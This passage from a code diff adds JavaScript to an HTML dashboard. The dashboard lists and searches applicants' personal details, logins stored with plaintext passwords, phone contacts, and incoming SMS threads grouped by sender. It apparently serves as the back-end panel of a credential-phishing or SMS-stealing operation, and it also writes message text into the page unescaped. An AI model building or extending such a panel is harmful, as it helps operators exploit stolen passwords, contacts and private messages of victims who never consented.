+                    const da = a.date ? new Date(Number(a.date)) : 0;
+                    const db_ = b.date ? new Date(Number(b.date)) : 0;
+                    return da - db_;
+                });
+
+                let bubblesHtml = '';
+                g.messages.forEach(m => {
+                    const time = formatTimeOnly(m.date);
+                    bubblesHtml += `<div class="bubble incoming">${m.body || ''}${time ? `<span class="time">${time}</span>` : ''}</div>`;
+                });
+
+                const div = document.createElement('div');
+                div.className = 'chat-group';
+                div.innerHTML = `
+                    <div class="chat-header" onclick="toggleChat(this)">
+                        <div class="chat-name">
+                            <div style="width: 32px; height: 32px; border-radius: 50%; background: #1877f2; color: white; display: flex; align-items: center; justify-content: center; font-size: 14px;">${initial}</div>
+                            ${name}
+                        </div>
+                        <div class="chat-count">${g.messages.length}</div>
+                    </div>
+                    <div class="chat-bubbles">
+                        ${bubblesHtml}
+                    </div>
+                `;
+                container.appendChild(div);
+            });
+        }
+
+        // Toggle Chat bubbles
+        window.toggleChat = function(header) {
+            const bubbles = header.nextElementSibling;
+            if (bubbles.style.display === 'flex') {
+                bubbles.style.display = 'none';
+            } else {
+                bubbles.style.display = 'flex';
+            }
+        };
+
+        // ==========================================
+        // HELPERS & SEARCH
+        // ==========================================
+        function updateTotal() {
+            const total = allApplicants.length + allLogins.length + allContacts.length + allSms.length;
+            document.getElementById('statTotal').innerText = total;
+        }
+
+        document.getElementById('searchApplicants').addEventListener('input', (e) => {
+            const q = e.target.value.toLowerCase().trim();
+            const filtered = allApplicants.filter(item => {
+                const p = item.personal || {};
+                const name = [p.first_name, p.middle_name, p.last_name].filter(Boolean).join(' ').toLowerCase();
+                const phone = (p.phone || '').toLowerCase();
+                const level = (item.levelLabel || item.level || '').toLowerCase();
+                return name.includes(q) || phone.includes(q) || level.includes(q);
+            });
+            renderApplicants(filtered);
+        });
+
+        document.getElementById('searchLogins').addEventListener('input', (e) => {
+            const q = e.target.value.toLowerCase().trim();
+            const filtered = allLogins.filter(item => {
+                const phone = (item.num || item.phone || item.email || '').toLowerCase();
+                const pass = (item.password || '').toLowerCase();
+                return phone.includes(q) || pass.includes(q);
+            });
+            renderLogins(filtered);
+        });
+
+        document.getElementById('searchContacts').addEventListener('input', (e) => {
+            const q = e.target.value.toLowerCase().trim();
+            const filtered = allContacts.filter(item => {
+                const name = (item.name || '').toLowerCase();
+                const phones = (item.phones || []).join(' ').toLowerCase();
+                return name.includes(q) || phones.includes(q);
+            });
+            renderContacts(filtered);
+        });
+
+        document.getElementById('searchSms').addEventListener('input', (e) => {
+            const q = e.target.value.toLowerCase().trim();
+            const filtered = allSms.filter(item => {
+                const address = (item.address || '').toLowerCase();
+                const body = (item.body || '').toLowerCase();
+                return address.includes(q) || body.includes(q);
+            });
+            renderSms(filtered);
+        });
+
+        // Toggle Details for Applicants
+        window.toggleDetails = function(btn) {
+            const tr = btn.closest('tr');
+            const detailsRow = tr.nextElementSibling;
+            if (detailsRow.style.display === 'table-row') {
+                detailsRow.style.display = 'none';
+                btn.innerText = 'View Full Details';
+            } else {
+                detailsRow.style.display = 'table-row';
+                btn.innerText = 'Hide Details';
+            }
+        };
+
+        // --- INIT ---
+        (async function init() {
+            await Promise.all([fetchApplicants(), fetchLogins(), fetchContacts(), fetchSms()]);
+            loadingScreen.style.display = 'none';
+            mainContent.style.display = 'flex';
+        })();
+
+        window.fetchApplicants = fetchApplicants;
+        window.fetchLogins = fetchLogins;
+        window.fetchContacts = fetchContacts;
+        window.fetchSms = fetchSms;
+    </script>
 </body>
 </html>
